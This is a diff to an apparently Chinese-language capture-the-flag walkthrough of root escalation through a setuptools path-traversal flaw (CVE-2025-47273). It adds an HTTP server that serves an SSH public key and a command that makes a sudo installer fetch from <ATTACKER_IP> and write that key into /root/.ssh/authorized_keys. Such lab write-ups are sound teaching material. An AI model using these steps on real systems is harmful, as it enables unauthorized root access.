@@ -122,15 +122,38 @@ $ /usr/bin/python3 -c 'import setuptools; print(setuptools.__version__, setuptoo
 
 setuptools 78.1.0 的 PackageIndex 下载逻辑会解析 URL 文件名并执行 URL 解码；没有验证解码后的路径是否仍在插件目录内时，编码的路径分隔符可能变成绝对路径。由于 Steve 可以通过 sudo 以 Root 身份运行安装器，路径越界写入继承 Root 权限。这对应 CVE-2025-47273，修复版本为 78.1.1。
 
-在攻击机生成 SSH 密钥，并启动一个对任意 URL 路径都返回公钥内容的 HTTP 服务。然后以 Steve 身份运行安装器：
+在攻击机生成 SSH 密钥，并准备一个对任意请求路径都返回公钥内容的 HTTP 服务。将以下内容保存为 `key_server.py`：
+
+~~~python
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from pathlib import Path
+
+class Handler(BaseHTTPRequestHandler):
+    def do_GET(self):
+        body = Path("authorized_keys").read_bytes()
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+HTTPServer(("0.0.0.0", 8000), Handler).serve_forever()
+~~~
 
 ~~~bash
 $ ssh-keygen -t ed25519 -N '' -f id_ed25519
 $ cp id_ed25519.pub authorized_keys
 $ python3 key_server.py
+~~~
 
-$ sudo /usr/bin/python3 /opt/font-tools/install_validator.py \
-  'http://<ATTACKER_IP>:8000/%2Froot%2F.ssh%2Fauthorized_keys'
+将下面的 Python 操作放入下一份归档的内部成员命令替换中，并通过 PHP 执行入口再次上传 `validation-job.zip`。该操作以 Steve 身份调用 sudo 安装器：
+
+~~~python
+import subprocess
+
+subprocess.run([
+    "sudo", "/usr/bin/python3", "/opt/font-tools/install_validator.py",
+    "http://<ATTACKER_IP>:8000/%2Froot%2F.ssh%2Fauthorized_keys"
+], check=True)
 ~~~
 
 使用对应私钥验证 Root 身份：
